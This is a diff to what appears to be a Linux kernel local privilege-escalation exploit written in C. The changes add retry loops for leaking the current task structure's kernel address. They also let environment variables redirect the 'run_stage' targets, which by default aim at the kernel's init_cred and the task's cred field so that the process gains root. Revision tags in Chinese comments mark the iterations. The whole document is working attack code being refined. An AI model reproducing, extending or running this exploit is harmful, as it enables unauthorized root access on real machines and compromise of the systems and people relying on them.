@@ -2551,7 +2551,8 @@ static int run_stage(uint64_t pc, uint64_t right)
         mark("stamp-main-done");
     }
     if (!waitms(&g_w_stamped, 3000)) { printf("[!] stage: W did not stamp\n"); stage_cleanup(g_fs); return 2; }
-    if (getenv("G12_WALK_SCHED")) {          /* ★A166: 用 sched_setattr 驱 walk */
+    if (getenv("G12_WALK_SCHED") && !g_cur) { mark("skip-walk g_cur=0"); }
+    else if (getenv("G12_WALK_SCHED")) {     /* ★A166: 用 sched_setattr 驱 walk（A224: g_cur=0 禁止触发） */
         struct { unsigned int size, policy; unsigned long long flags;
                  int nice; unsigned int priority;
                  unsigned long long rt, dl, period; } sa;
@@ -2745,6 +2746,10 @@ int main(int argc, char **argv)
         if (!leak_current()) {
             printf("[!] current unavailable - cred-only path\n");
             g_cur = 0;
+            { int _ri; for (_ri = 0; _ri < 8 && !g_cur; _ri++) {   /* \u2605A224: \u6cc4\u6f0f\u91cd\u8bd5 */
+                leak_current_v4(); if (!g_cur) leak_current_v5(); if (!g_cur) leak_current();
+                if (!g_cur) ms(80); }
+              mark(g_cur ? "g_cur=retry-ok" : "g_cur=retry-failed"); }
         }
     }
     }
@@ -2866,7 +2871,10 @@ skip_r1:
         {
             int attempt, ok = 0;
             for (attempt = 0; attempt < 3 && !ok; attempt++) {
-                if (run_stage(g_text + OFF_INIT_CRED, g_cur + TASK_CRED)) {
+                if (run_stage(getenv("G12_R2_PC_REL") ? g_text + (uint64_t)strtoull(getenv("G12_R2_PC_REL"), NULL, 0)
+                                   : env_u64("G12_R2_PC", g_text + OFF_INIT_CRED),
+                              getenv("G12_R2_RIGHT_REL") ? g_text + (uint64_t)strtoull(getenv("G12_R2_RIGHT_REL"), NULL, 0)
+                                   : env_u64("G12_R2_RIGHT", g_cur + TASK_CRED))) {   /* \u2605A225: r2 \u53ef\u7528 env \u6307\u5b9a */
                     mark("r2-failed"); return 3;
                 }
                 mark("r2-done");
@@ -2879,7 +2887,9 @@ skip_r1:
         if (g_probe == 31) {
             int attempt, ok = 0;
             for (attempt = 0; attempt < 3 && !ok; attempt++) {
-                if (run_stage(g_text + OFF_INIT_CRED, g_cur + 0x7e0)) {
+                if (run_stage(getenv("G12_R3_PC_REL") ? g_text + (uint64_t)strtoull(getenv("G12_R3_PC_REL"), NULL, 0)
+                                   : env_u64("G12_R3_PC", g_text + OFF_INIT_CRED),
+                              env_u64("G12_R3_RIGHT", g_cur + 0x7e0))) {   /* \u2605A225 */
                     mark("r3-failed"); return 3;
                 }
                 mark("r3-done");
